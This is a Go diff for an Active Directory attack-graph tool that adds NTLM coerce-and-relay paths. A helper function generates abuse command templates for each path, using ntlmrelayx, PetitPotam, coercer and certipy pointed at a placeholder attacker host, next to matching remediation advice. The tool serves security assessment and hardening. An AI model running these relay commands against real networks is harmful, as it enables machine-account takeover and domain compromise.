@@ -7,6 +7,7 @@ import (
 	"github.com/Adarsh-S-R/KeylineAD/internal/acl"
 	"github.com/Adarsh-S-R/KeylineAD/internal/adcs"
 	"github.com/Adarsh-S-R/KeylineAD/internal/model"
+	"github.com/Adarsh-S-R/KeylineAD/internal/relay"
 )
 
 // Build constructs an in-memory AD + ADCS attack graph from ScanData and resolves Tier-0 paths.
@@ -1015,6 +1016,21 @@ func Build(data *model.ScanData) *Graph {
 		}
 	}
 
+	// Coerce-and-relay NTLM edges (BloodHound CE edge names): any authenticated
+	// user can coerce a computer and relay its machine account somewhere that
+	// accepts it, ending in control of the target computer.
+	if relayPaths, _ := relay.Paths(data); len(relayPaths) > 0 {
+		authUsers := ensurePrincipalNode("S-1-5-11", "NT AUTHORITY\\Authenticated Users", "Group")
+		for _, p := range relayPaths {
+			tgtID := p.TargetSID
+			if nodeMap[tgtID] == nil {
+				continue
+			}
+			poc, rem := relayEdgeText(p)
+			addEdge(authUsers, tgtID, p.Kind, false, false, p.Explanation, poc, rem)
+		}
+	}
+
 	for _, n := range nodeMap {
 		g.Nodes = append(g.Nodes, *n)
 		if n.IsTier0 {
@@ -1228,4 +1244,41 @@ func parentDNOf(dn string) string {
 		return ""
 	}
 	return strings.TrimSpace(dn[idx+1:])
+}
+
+// relayEdgeText gives the abuse command and the fix for a coerce-and-relay edge.
+func relayEdgeText(p relay.Path) (poc, rem string) {
+	coerced := "<coerced host>"
+	if len(p.Coerced) > 0 {
+		coerced = strings.ToLower(p.Coerced[0])
+	}
+	to := "<relay target>"
+	if len(p.RelayTo) > 0 {
+		to = strings.ToLower(p.RelayTo[0])
+	}
+	switch p.Kind {
+	case relay.KindSMB:
+		return fmt.Sprintf("impacket-ntlmrelayx -t smb://%s -smb2support -socks ; coercer coerce -t %s -l <attacker_ip> -u '<user>' -p '<pass>'", strings.ToLower(p.TargetName), coerced),
+			"Require SMB signing on " + p.TargetName + " and remove computer accounts from its local Administrators"
+	case relay.KindLDAP, relay.KindLDAPS:
+		scheme := "ldap"
+		fix := "Enforce LDAP signing (LDAPServerIntegrity=2) on every DC"
+		if p.Kind == relay.KindLDAPS {
+			scheme = "ldaps"
+			fix = "Require LDAPS channel binding (LdapEnforceChannelBinding=2) on every DC"
+		}
+		return fmt.Sprintf("impacket-ntlmrelayx -t %s://%s --delegate-access ; PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' %s", scheme, to, coerced),
+			fix + ", and stop the WebClient service on " + p.TargetName + " if it is not needed"
+	case relay.KindADCS:
+		tmpl := "Machine"
+		if p.TargetIsDC {
+			tmpl = "DomainController"
+		}
+		return fmt.Sprintf("impacket-ntlmrelayx -t http://%s/certsrv/certfnsh.asp -smb2support --adcs --template %s ; PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> %s", to, tmpl, coerced),
+			"Disable NTLM on the CA web enrollment endpoints or require HTTPS with Extended Protection (EPA)"
+	case relay.KindADCSRPC:
+		return fmt.Sprintf("certipy relay -target rpc://%s -ca '%s' ; PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> %s", to, p.RelayTo[0], coerced),
+			"Enable IF_ENFORCEENCRYPTICERTREQUEST on the CA (certutil -setreg CA\\InterfaceFlags +IF_ENFORCEENCRYPTICERTREQUEST)"
+	}
+	return "", ""
 }
